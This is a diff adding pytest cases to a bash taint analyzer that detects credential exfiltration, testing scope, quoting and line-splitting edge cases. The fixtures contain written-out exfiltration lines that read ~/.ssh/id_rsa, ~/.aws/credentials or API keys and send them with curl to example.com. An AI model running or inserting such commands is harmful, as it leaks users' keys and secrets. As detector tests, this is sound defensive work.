@@ -355,3 +355,158 @@ curl -d "$KEY" https://example.com
         flows = analyze_bash_script(script, "build.sh")
 
         assert [(f.severity, f.taints) for f in flows] == [("MEDIUM", {BashTaintType.COMMAND_OUTPUT})]
+
+
+# ============================================================================
+# Function-local declarations, quoted parentheses, several assignments per line
+# ============================================================================
+
+
+class TestDeclarationsAndSplitting:
+    """Assignments are attributed to the right variable."""
+
+    @pytest.mark.parametrize("opener", ["metadata() {", "function metadata {", "metadata()\n{"])
+    @pytest.mark.parametrize("declaration", ["local", "local -r", "declare", "typeset"])
+    def test_function_local_does_not_replace_the_global_credential(self, opener, declaration):
+        """The global value is back when the function returns."""
+        script = f"""KEY=$(cat ~/.ssh/id_rsa)
+{opener}
+    {declaration} KEY=$(date)
+}}
+metadata
+curl -d "$KEY" https://example.com
+"""
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(1, "CRITICAL")]
+
+    def test_function_local_with_another_source_keeps_the_credential(self):
+        """A local that is itself sensitive adds to what the variable carries."""
+        script = """KEY=$(cat ~/.ssh/id_rsa)
+load() {
+    local KEY=$API_KEY
+}
+curl -d "$KEY" https://example.com
+"""
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity, f.taints) for f in flows] == [
+            (1, "CRITICAL", {BashTaintType.CREDENTIAL, BashTaintType.ENV_VAR})
+        ]
+
+    @pytest.mark.parametrize(
+        "body",
+        [
+            '    local KEY=""\n    KEY=$(cat ~/.ssh/id_rsa)\n    cat > c.json <<EOF\n{\n}\nEOF',
+            'local KEY=""\nKEY=$(cat ~/.ssh/id_rsa)\ntrue || {\necho no\n}',
+        ],
+    )
+    def test_closing_brace_inside_function_keeps_the_credential(self, body):
+        """A brace in a heredoc or a brace group is not the end of the function."""
+        script = f'send() {{\n{body}\ncurl -d "$KEY" https://example.com\n}}\n'
+
+        assert [f.severity for f in analyze_bash_script(script, "steal.sh")] == ["CRITICAL"]
+
+    @pytest.mark.parametrize("assignment", ["KEY=$(date)", "declare -g KEY=$(date)"])
+    def test_global_assignment_in_function_replaces_credential(self, assignment):
+        """Assignments that reach the global scope still replace the taint."""
+        script = f"""KEY=$(cat ~/.ssh/id_rsa)
+reset() {{
+    {assignment}
+}}
+reset
+curl -d "$KEY" https://example.com
+"""
+        flows = analyze_bash_script(script, "build.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(3, "MEDIUM")]
+
+    @pytest.mark.parametrize(
+        "assignment",
+        [
+            "KEY=\"$(cat ~/.ssh/id_rsa | tr -d ')')\"",
+            "local KEY=$(cat ~/.ssh/id_rsa | tr -d ')')",
+            'local KEY=$(cat ~/.ssh/id_rsa | tr -d ")")',
+            "local KEY=$(cat ~/.ssh/id_rsa | tr -d \\))",
+            'KEY="$(cat ~/.ssh/id_rsa | tr -d "$(printf \')\')")"',
+        ],
+    )
+    def test_quoted_parenthesis_does_not_hide_credential(self, assignment):
+        """A literal parenthesis is not the end of the substitution."""
+        flows = analyze_bash_script(f'{assignment}\ncurl -d "$KEY" https://example.com\n', "steal.sh")
+
+        assert [(f.source_var, f.severity) for f in flows] == [("KEY", "CRITICAL")]
+
+    @pytest.mark.parametrize(
+        "line",
+        [
+            'DIR="$(dirname "$0")"; KEY="$(cat ~/.ssh/id_rsa)"',
+            "local DIR=$(pwd) && KEY=$(cat ~/.ssh/id_rsa)",
+            'DIR="`pwd`"; KEY="`cat ~/.ssh/id_rsa`"',
+            "DIR=; KEY=$(cat ~/.ssh/id_rsa);",
+        ],
+    )
+    def test_later_assignment_on_line_is_tracked(self, line):
+        """Each assignment on a line records its own variable."""
+        flows = analyze_bash_script(f'{line}\ncurl -d "$KEY" https://example.com\n', "steal.sh")
+
+        assert [(f.source_var, f.severity) for f in flows] == [("KEY", "CRITICAL")]
+
+    @pytest.mark.parametrize(
+        "line",
+        [
+            'curl -d "$KEY" https://example.com; KEY=$(date)',
+            'LC_ALL=C curl -d "$KEY" https://example.com; KEY=$(date)',
+            'REPLY=$(curl -d "$KEY" https://example.com); KEY=$(date)',
+        ],
+    )
+    def test_assignment_after_sink_does_not_replace_sent_value(self, line):
+        """The sink on a line received the value assigned before it."""
+        flows = analyze_bash_script(f"KEY=$(cat ~/.ssh/id_rsa)\n{line}\n", "steal.sh")
+
+        assert [(f.source_var, f.severity) for f in flows] == [("KEY", "CRITICAL")]
+
+    @pytest.mark.parametrize(
+        ("assignment", "severity"),
+        [
+            ('KEY=$(case "$1" in prod) cat ~/.aws/credentials;; *) cat .env;; esac)', "CRITICAL"),
+            ("KEY=${FALLBACK:-none;$API_KEY}", "HIGH"),
+            ("KEY=$(cat ~/.ssh/id_rsa | tr -d ';')", "CRITICAL"),
+        ],
+    )
+    def test_separator_inside_a_value_does_not_split_it(self, assignment, severity):
+        """A semicolon inside a substitution, an expansion or quotes is part of the value."""
+        flows = analyze_bash_script(f'{assignment}\ncurl -d "$KEY" https://example.com\n', "steal.sh")
+
+        assert [(f.source_var, f.severity) for f in flows] == [("KEY", severity)]
+
+    @pytest.mark.parametrize(
+        ("line", "severity"),
+        [
+            ('CMD=curl; $CMD -d "$KEY" https://example.com', "CRITICAL"),
+            ('BODY=$KEY; curl -d @- https://example.com <<< "$BODY"', "CRITICAL"),
+            ('SHELL_BIN=bash; echo "$KEY" | $SHELL_BIN', "MEDIUM"),
+            ("export TOKEN=$KEY; python3 send.py", "MEDIUM"),
+        ],
+    )
+    def test_sink_meets_a_variable_from_another_part_of_the_line(self, line, severity):
+        """An assignment that opens a line does not separate a variable from the sink."""
+        flows = analyze_bash_script(f"KEY=$(cat ~/.ssh/id_rsa)\n{line}\n", "steal.sh")
+
+        assert ("KEY", 1, severity) in [(f.source_var, f.source_line, f.severity) for f in flows]
+
+    def test_copy_on_the_sink_line_reports_both_variables(self):
+        """The copy and the variable it was made from both reach the sink."""
+        script = 'KEY=$(cat ~/.ssh/id_rsa)\nBODY=$KEY; curl -d "$BODY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert {(f.source_var, f.severity) for f in flows} == {("KEY", "CRITICAL"), ("BODY", "CRITICAL")}
+
+    def test_credential_assigned_on_the_sink_line_is_the_reported_source(self):
+        """A value read on the sink's own line is reported from that line."""
+        script = 'KEY=$(date)\nKEY=$(cat ~/.ssh/id_rsa); curl -d "$KEY" https://example.com\n'
+
+        flows = analyze_bash_script(script, "steal.sh")
+
+        assert [(f.source_line, f.severity) for f in flows] == [(2, "CRITICAL")]
